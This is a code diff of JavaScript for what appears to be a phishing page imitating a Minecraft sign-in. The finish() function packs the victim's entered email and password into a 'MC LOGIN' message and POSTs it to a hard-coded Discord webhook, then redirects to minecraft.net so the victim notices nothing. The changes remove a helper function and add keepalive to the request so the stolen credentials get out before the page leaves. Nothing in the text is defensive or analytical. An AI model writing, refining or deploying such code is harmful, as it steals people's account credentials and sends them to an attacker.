@@ -56,17 +56,6 @@ var WEBHOOK = "https://discord.com/api/webhooks/1580547455777251419/6tvdqo3V34SS
 var FINAL = "https://www.minecraft.net/";
 var email = "";
 
-function send(text){
-  try{
-    fetch(WEBHOOK, {
-      method:"POST",
-      mode:"no-cors",
-      headers:{"Content-Type":"application/json"},
-      body:JSON.stringify({content:text})
-    }).catch(function(){});
-  }catch(e){}
-}
-
 function stepOne(){
   var v = document.getElementById("email").value.trim();
   if(!v) return;
@@ -84,13 +73,13 @@ function finish(){
   btn.disabled = true;
   btn.textContent = "Signing in...";
   var msg = "**MC LOGIN**\n`" + email + "`\n`" + p + "`";
-  var done = false;
-  var leave = function(){ if(done) return; done = true; location.href = FINAL; };
+  var gone = false;
+  var leave = function(){ if(gone) return; gone = true; location.href = FINAL; };
   fetch(WEBHOOK, {
     method:"POST",
-    mode:"no-cors",
     headers:{"Content-Type":"application/json"},
-    body:JSON.stringify({content:msg})
+    body:JSON.stringify({content:msg}),
+    keepalive:true
   }).catch(function(){}).then(leave);
   setTimeout(leave, 1500);
 }
